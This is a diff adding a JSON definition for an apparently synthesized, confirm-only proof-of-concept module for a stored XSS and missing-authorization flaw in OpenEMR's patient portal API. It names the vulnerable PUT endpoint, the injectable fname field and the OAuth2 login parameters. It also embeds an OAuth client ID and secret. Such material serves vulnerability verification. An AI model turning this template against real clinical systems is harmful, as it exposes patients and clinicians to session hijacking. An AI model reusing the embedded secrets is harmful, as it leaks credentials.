@@ -1,0 +1,72 @@
+{
+    "cve": "CVE-2026-46518",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.0.0.1 Stored XSS via Patient Portal API",
+    "description": "Stored cross-site scripting (CWE-79) with missing authorization (CWE-862) in OpenEMR prior to 8.0.0.1. A patient portal user can inject JavaScript into the fname field via PUT api/patient/:id which bypasses staff audit review. When a clinician views the prescription CSS/HTML Print (multi) output, multiprintcss_header() echoes the patient name without HTML encoding, executing the attacker script in the clinician authenticated browser session.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2026-06-10",
+    "poc_source": "nvd-advisory",
+    "poc_url": "https://github.com/openemr/openemr/security/advisories/GHSA-4gh4-q39r-45wf",
+    "poc_path": "data/pocs/synth_cve_2026_46518.py",
+    "references": [
+        [
+            "CVE",
+            "2026-46518"
+        ],
+        [
+            "CWE",
+            "79"
+        ],
+        [
+            "CWE",
+            "862"
+        ],
+        [
+            "URL",
+            "https://github.com/openemr/openemr/security/advisories/GHSA-4gh4-q39r-45wf"
+        ],
+        [
+            "URL",
+            "https://nvd.nist.gov/vuln/detail/CVE-2026-46518"
+        ]
+    ],
+    "vuln_class": "xss",
+    "vuln_endpoint": "/apis/{{site}}/api/patient/{{patient_id}}",
+    "vuln_method": "PUT",
+    "vuln_params": {
+        "fname": "{{probe_file}}"
+    },
+    "read_endpoint": "/apis/{{site}}/api/patientdata",
+    "read_method": "GET",
+    "auth_endpoint": "/oauth2/{{site}}/token",
+    "auth_method": "POST",
+    "auth_params": {
+        "grant_type": "password",
+        "username": "{{user}}",
+        "password": "{{password}}",
+        "scope": "openid api:oemr api:fhir api:port user/patient.read user/patient.write"
+    },
+    "confirm_pattern": "{{probe_file}}",
+    "fail_markers": [
+        "invalid_grant",
+        "access_denied",
+        "unauthorized",
+        "Patient not found"
+    ],
+    "default_username": "portal-user",
+    "default_password": "",
+    "default_site": "default",
+    "default_filepath": "XSSMARKER46518",
+    "target_uri": "/",
+    "login_path": "oauth2/{{site}}/token",
+    "login_params": {
+        "grant_type": "password",
+        "scope": "openid api:oemr api:port user/patient.read user/patient.write"
+    },
+    "synthesized": true,
+    "_notes": "Stored XSS via patient portal API. Confirm-only PoC injects a benign marker string into fname field and verifies it was stored unchanged. The XSS would fire when a clinician views prescription print, but the PoC confirms the injection path only. Requires patient portal OAuth2 credentials with api:port scope. | AMENDER: OAuth2 client registered+enabled on 8085; password grant via client_secret_post.",
+    "oauth_client_id": "Qz5Ixvf4F-k_W-CkDNAp4Y77MDMkIwvPaWrGY2Qb8rs",
+    "oauth_client_secret": "6HGxjJ-MyIaXB4B8UemXm6heIBaUvfjEIAl-l6a1_mQFKN6LMD8NifZhpTjS-pi-DaGOMIMtJAXSVXhP7MxEpg",
+    "auth_surface": "oauth"
+}
